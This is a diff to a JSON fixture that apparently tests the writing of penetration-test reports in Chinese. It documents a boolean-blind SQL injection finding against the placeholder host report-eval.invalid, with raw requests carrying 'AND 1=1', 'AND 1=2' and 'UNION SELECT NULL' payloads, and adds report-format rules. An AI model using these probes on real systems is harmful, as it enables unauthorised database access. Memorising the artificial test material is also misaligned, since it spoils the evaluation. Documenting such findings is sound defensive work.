@@ -20,7 +20,88 @@
       "conclusion": "已登录用户的正常关键词 alpha 返回 1 条测试商品。在相同关键词后追加真假 SQL 条件，每种条件重复两次，真条件都返回 1 条，假条件都返回 0 条。UNION 请求返回 400，未取得查询结果。",
       "conditions": [
         "需普通用户身份，测试参数为 name。"
-      ]
+      ],
+      "severity": "high",
+      "severity_note": "布尔盲注成立：真假条件响应稳定分化且各重复两次；UNION 被拦截，未注入出数据",
+      "profile": {
+        "vuln_type": "SQL 注入（布尔盲注）",
+        "cwe": "CWE-89",
+        "assets": [
+          "report-eval.invalid"
+        ],
+        "urls": [
+          "https://report-eval.invalid/api/products"
+        ],
+        "impact": "已登录用户可通过查询参数控制商品查询的结果集",
+        "accounts": "测试账号 user-a 为项目自建的普通用户。",
+        "harms": [
+          "真假 SQL 条件使结果集在 1 条与 0 条之间稳定分化（各重复两次），查询参数进入服务端 SQL 判定",
+          "UNION 请求被 400 拦截，未取得数据导出"
+        ],
+        "fixes": [
+          "商品查询参数改为参数化查询",
+          "对查询入口补 SQL 注入回归用例"
+        ],
+        "steps": [
+          {
+            "title": "基线：正常关键词 alpha 返回 1 条",
+            "context": "已登录普通用户",
+            "request": "GET /api/products?name=alpha HTTP/1.1\nHost: report-eval.invalid\nX-Eval-Actor: user-a\nContent-Length: 0",
+            "result": "HTTP/1.1 200 OK\nContent-Type: application/json\nContent-Length: 55\n\n{\"items\":[{\"id\":\"product-a\",\"name\":\"alpha\"}],\"total\":1}",
+            "evidence": [
+              "E01-request.txt",
+              "E01-response.txt"
+            ]
+          },
+          {
+            "title": "真条件：追加 AND 1=1 仍返回 1 条",
+            "context": "URL 编码后随关键词提交",
+            "request": "GET /api/products?name=alpha%27%20AND%201%3D1--%20 HTTP/1.1\nHost: report-eval.invalid\nX-Eval-Actor: user-a\nContent-Length: 0",
+            "result": "HTTP/1.1 200 OK\nContent-Type: application/json\nContent-Length: 55\n\n{\"items\":[{\"id\":\"product-a\",\"name\":\"alpha\"}],\"total\":1}",
+            "evidence": [
+              "E02-request.txt",
+              "E02-response.txt"
+            ]
+          },
+          {
+            "title": "假条件：追加 AND 1=2 返回 0 条",
+            "request": "GET /api/products?name=alpha%27%20AND%201%3D2--%20 HTTP/1.1\nHost: report-eval.invalid\nX-Eval-Actor: user-a\nContent-Length: 0",
+            "result": "HTTP/1.1 200 OK\nContent-Type: application/json\nContent-Length: 22\n\n{\"items\":[],\"total\":0}",
+            "evidence": [
+              "E03-request.txt",
+              "E03-response.txt"
+            ]
+          },
+          {
+            "title": "真条件重复验证：仍返回 1 条",
+            "context": "同一请求重复发送，排除偶发",
+            "request": "GET /api/products?name=alpha%27%20AND%201%3D1--%20 HTTP/1.1\nHost: report-eval.invalid\nX-Eval-Actor: user-a\nContent-Length: 0",
+            "result": "HTTP/1.1 200 OK\nContent-Type: application/json\nContent-Length: 55\n\n{\"items\":[{\"id\":\"product-a\",\"name\":\"alpha\"}],\"total\":1}",
+            "evidence": [
+              "E04-request.txt",
+              "E04-response.txt"
+            ]
+          },
+          {
+            "title": "假条件重复验证：仍返回 0 条",
+            "request": "GET /api/products?name=alpha%27%20AND%201%3D2--%20 HTTP/1.1\nHost: report-eval.invalid\nX-Eval-Actor: user-a\nContent-Length: 0",
+            "result": "HTTP/1.1 200 OK\nContent-Type: application/json\nContent-Length: 22\n\n{\"items\":[],\"total\":0}",
+            "evidence": [
+              "E05-request.txt",
+              "E05-response.txt"
+            ]
+          },
+          {
+            "title": "UNION 尝试：返回 400，未取得查询结果",
+            "request": "GET /api/products?name=alpha%27%20UNION%20SELECT%20NULL--%20 HTTP/1.1\nHost: report-eval.invalid\nX-Eval-Actor: user-a\nContent-Length: 0",
+            "result": "HTTP/1.1 400 Bad Request\nContent-Type: application/json\nContent-Length: 26\n\n{\"error\":\"query_rejected\"}",
+            "evidence": [
+              "E06-request.txt",
+              "E06-response.txt"
+            ]
+          }
+        ]
+      }
     }
   ],
   "evidence": [
@@ -95,7 +176,11 @@
   "guide": {
     "must_preserve": [
       "保留相同基线、两组真假条件及各重复两次的结果。",
-      "说明 UNION 失败，不能写成全部注入方式均成功。"
+      "说明 UNION 失败，不能写成全部注入方式均成功。",
+      "每洞按十段骨架出稿（名称、等级与定级依据、类型与 CWE、影响资产、漏洞URL、描述、测试账号与会话上下文、复现步骤、危害、修复建议、核验记录），没有的段如实不写。",
+      "逐字槽位——URL、资产、类型与 CWE、等级与依据、步骤的请求块与结果、证据引用、核验记录、概况计数——原样转写，不改写、不汇总、不重排。",
+      "概况的各等级结论数与事实的等级分解一致。",
+      "正文为简体中文；接口路径、报文、字段名、命令、标识符保持原文。"
     ],
     "must_not_claim": [
       "不得声称已逐位推断、读取或导出数据库数据，数据库类型已确定，能够执行系统命令或修改数据。"
